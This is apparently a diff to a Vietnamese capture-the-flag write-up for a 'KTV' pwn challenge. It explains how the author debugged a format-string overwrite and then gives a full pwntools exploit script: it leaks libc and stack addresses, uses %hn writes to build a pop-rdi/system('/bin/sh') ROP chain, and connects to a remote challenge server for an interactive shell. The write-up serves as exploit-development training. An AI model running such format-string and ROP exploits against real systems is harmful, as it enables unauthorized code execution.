@@ -1050,7 +1050,7 @@ package1 = {
     (pop_rdi >> 48) & 0xffff:rip + 6,
 
 }
-order1 = sorted(package1, key=package1.get)
+order1 = sorted(package1)
 package2 = {
     (binsh >> 0) & 0xffff:rip +8,
     (binsh >> 16) & 0xffff:rip + 10,
@@ -1136,7 +1136,7 @@ p.sendlineafter(b'lyrics: ', payload)
 payload = b'A\n'
 payload += f'%{(order1[0]-12)%0x10000}c%16$hn'.encode()
 payload += f'%{order1[1]-order1[0]}c%17$hn'.encode()
-payload += f'%{order1[2]-order1[1]}c%$hn'.encode()
+payload += f'%{order1[2]-order1[1]}c%18$hn'.encode()
 payload += f'%{order1[3]-order1[2]}c%19$hn'.encode()
 payload = payload.ljust(64, b'\x00')
 payload += p64(package1[order1[0]])
@@ -1149,6 +1149,202 @@ p.sendlineafter(b'lyrics: ', payload)
 
 ```
 - Em đã tính đúng vị trí trỏ vào để ghi đè địa chỉ nhưng lúc chạy thì bị lỗi.
-- Cụ thể là địa chỉ chuỗi /bin/sh bị ghi sai
+- Cụ thể khi em kiểm tra sau mỗi lần printf thì đến lượt /bin/sh là địa chỉ bị ghi sai
+
+<img width="925" height="722" alt="Screenshot 2026-12-30 212834" src="https://github.com/user-attachments/assets/02426896-8f86-4e76-89c2-2e51fca75c88" />
+
+- Sau lần printf cuối cùng thì có vẻ địa chỉ /bin/sh đã bị đổi, nên em bắt đầu đi từng lệnh từ sau lần printf thứ 3 (ghi /bin/sh)
+
+
+<img width="1343" height="618" alt="Screenshot 2026-12-30 213332" src="https://github.com/user-attachments/assets/edbf0f9b-e4ec-446d-b0c7-6de458bcffe5" />
+
+- Nguyên nhân chính làm cho địa chỉ /bin/sh thay đổi là do hmaf scanf ở main, sau khi chọn option là số 2, nó đã ghi đè số 2 chiếm 4 byte cuối vào vị trí mà em ghi /bin/sh.
+- Giờ hướng giải quyết của em là phải ghi lại chuỗi /bin/sh đó trong lúc ghi pop_rdi.
+- Nhưng buffer chỉ có 100 byte mà chuỗi pop_rdi của em mất 96 byte nên không đủ chỗ cho /bin/sh
+- Nên em phải bỏ bớt 2 byte cuối (là byte null) của pop_rdi. Do địa chỉ saved-rip ban đầu cũng có 2 byte null ở cuối nên lúc ghi pop_rdi chỉ cần ghi 6 byte thôi, nên em sẽ bỏ 2 byte cuối của pop_rdi để thay bằng 2 byte của /bin/sh
+
+### Sửa lại Package1
+```py
+package1 = {
+    rip:(pop_rdi >> 0) & 0xffff,
+    rip + 2:(pop_rdi >> 16) & 0xffff,
+    rip + 4:(pop_rdi >> 32) & 0xffff,
+    rip + 12:(binsh >> 32) & 0xffff,
+
+}
+order1 = sorted(package1, key=package1.get)
+```
+### Sửa lại pop_rdi
+```py
+payload = b'A\n'
+payload += f'%{(package1[order1[0]]-12) % 0x10000or 0x10000}c%16$hn'.encode()
+payload += f'%{(package1[order1[1]]-package1[order1[0]])%0x10000or 0x10000}c%17$hn'.encode()
+payload += f'%{(package1[order1[2]]-package1[order1[1]])%0x10000or 0x10000}c%18$hn'.encode()
+payload += f'%{(package1[order1[3]]-package1[order1[2]])%0x10000or 0x10000}c%19$hn'.encode()
+payload = payload.ljust(64, b'\x00')
+payload += p64(order1[0])
+payload += p64(order1[1])
+payload += p64(order1[2])
+payload += p64(order1[3])
+
+p.sendlineafter(b'choice: ', b'2')
+p.sendlineafter(b'lyrics: ', payload)
+```
+
+<img width="600" height="193" alt="Screenshot 2026-12-30 215145" src="https://github.com/user-attachments/assets/db20ff76-b6e7-443a-b7d1-ab329629e5de" />
+
+# Script của em
+```py
+#!/usr/bin/env python3
+
+from pwn import *
+
+exe = ELF('KTV_patched', checksec=False)
+libc = ELF("./libc.so.6",checksec=False)
+ld = ELF("./ld-2.43.so",checksec=False)
+context.binary = exe
+
+
+if args.LOCAL:
+    p = process([exe.path])
+    if args.GDB:
+        gdb.attach(p,gdbscript='''
+            
+            ''')
+else:
+    p = remote("62.171.183.36", 30015)
+
+### LEAK LIBC 0x1db799
+p.sendlineafter(b'choice: ', b'1')
+p.sendafter(b'name: ', b'A'*0x28)
+
+p.recvuntil(b'A'*0x28)
+libc_leak = u64(p.recvn(6) + b'\x00\x00')
+log.info("LIBC LEAK: " + hex(libc_leak))
+libc.address = libc_leak - 0x8ea5a
+log.info("LIBC BASE: " + hex(libc.address))
+
+### LEAK STACK
+p.sendlineafter(b'choice: ', b'1')
+p.sendafter(b'name: ', b'A'*0x20)
+
+p.recvuntil(b'A'*0x20)
+stack_leak = u64(p.recvn(6) + b'\x00\x00')
+log.info("STACK LEAK: " + hex(stack_leak))
+
+### FORMAT STRING
+pop_rdi = 0x000000000011b9ba + libc.address
+binsh = next(libc.search(b'/bin/sh'))
+ret = 0x00000000000289fe + libc.address
+system = libc.sym['system']
+rip = stack_leak + 0x18
+package1 = {
+    rip:(pop_rdi >> 0) & 0xffff,
+    rip + 2:(pop_rdi >> 16) & 0xffff,
+    rip + 4:(pop_rdi >> 32) & 0xffff,
+    rip + 12:(binsh >> 32) & 0xffff,
+
+}
+order1 = sorted(package1, key=package1.get)
+package2 = {
+    (binsh >> 0) & 0xffff:rip +8,
+    (binsh >> 16) & 0xffff:rip + 10,
+    (binsh >> 32) & 0xffff:rip + 12,
+    (binsh >> 48) & 0xffff:rip + 14,
+
+
+}
+order2 = sorted(package2)
+
+package3 = {
+    (ret >> 0) & 0xffff:rip + 16,
+    (ret >> 16) & 0xffff:rip + 18,
+    (ret >> 32) & 0xffff:rip + 20,
+    (ret >> 48) & 0xffff:rip + 22,
+
+}
+order3 = sorted(package3)
+
+package4 = {
+    (system >> 0) & 0xffff:rip + 24,
+    (system >> 16) & 0xffff:rip + 26,
+    (system >> 32) & 0xffff:rip + 28,
+    (system >> 48) & 0xffff:rip + 30,
+
+}
+order4 = sorted(package4)
+
+print(package2)    
+print(order2)    
+print(package1)
+print(order1)
+print(hex(pop_rdi))
+### SYSTEM OVERWRITE
+payload = b'A\n'
+payload += f'%{(order4[0]-12)% 0x10000}c%16$hn'.encode()
+payload += f'%{order4[1]-order4[0]}c%17$hn'.encode()
+payload += f'%{order4[2]-order4[1]}c%18$hn'.encode()
+payload += f'%{order4[3]-order4[2]}c%19$hn'.encode()
+payload = payload.ljust(64, b'\x00')
+payload += p64(package4[order4[0]])
+payload += p64(package4[order4[1]])
+payload += p64(package4[order4[2]])
+payload += p64(package4[order4[3]])
+
+p.sendlineafter(b'choice: ', b'2')
+p.sendlineafter(b'lyrics: ', payload)
+
+### RET OVERWRITE
+payload = b'A\n'
+payload += f'%{(order3[0]-12)% 0x10000}c%16$hn'.encode()
+payload += f'%{order3[1]-order3[0]}c%17$hn'.encode()
+payload += f'%{order3[2]-order3[1]}c%18$hn'.encode()
+payload += f'%{order3[3]-order3[2]}c%19$hn'.encode()
+payload = payload.ljust(64, b'\x00')
+payload += p64(package3[order3[0]])
+payload += p64(package3[order3[1]])
+payload += p64(package3[order3[2]])
+payload += p64(package3[order3[3]])
+
+p.sendlineafter(b'choice: ', b'2')
+p.sendlineafter(b'lyrics: ', payload)
+
+### /BIN/SH OVERWRITE
+payload = b'A\n'
+payload += f'%{(order2[0]-12)% 0x10000}c%16$hn'.encode()
+payload += f'%{order2[1]-order2[0]}c%17$hn'.encode()
+payload += f'%{order2[2]-order2[1]}c%18$hn'.encode()
+payload += f'%{order2[3]-order2[2]}c%19$hn'.encode()
+payload = payload.ljust(64, b'\x00')
+payload += p64(package2[order2[0]])
+payload += p64(package2[order2[1]])
+payload += p64(package2[order2[2]])
+payload += p64(package2[order2[3]])
+
+
+p.sendlineafter(b'choice: ', b'2')
+p.sendlineafter(b'lyrics: ', payload)
+
+### POP RDI OVERWRITE
+
+payload = b'A\n'
+payload += f'%{(package1[order1[0]]-12) % 0x10000or 0x10000}c%16$hn'.encode()
+payload += f'%{(package1[order1[1]]-package1[order1[0]])%0x10000or 0x10000}c%17$hn'.encode()
+payload += f'%{(package1[order1[2]]-package1[order1[1]])%0x10000or 0x10000}c%18$hn'.encode()
+payload += f'%{(package1[order1[3]]-package1[order1[2]])%0x10000or 0x10000}c%19$hn'.encode()
+payload = payload.ljust(64, b'\x00')
+payload += p64(order1[0])
+payload += p64(order1[1])
+payload += p64(order1[2])
+payload += p64(order1[3])
+
+p.sendlineafter(b'choice: ', b'2')
+p.sendlineafter(b'lyrics: ', payload)
+
+
+p.interactive() 
+
+```
+
 
 
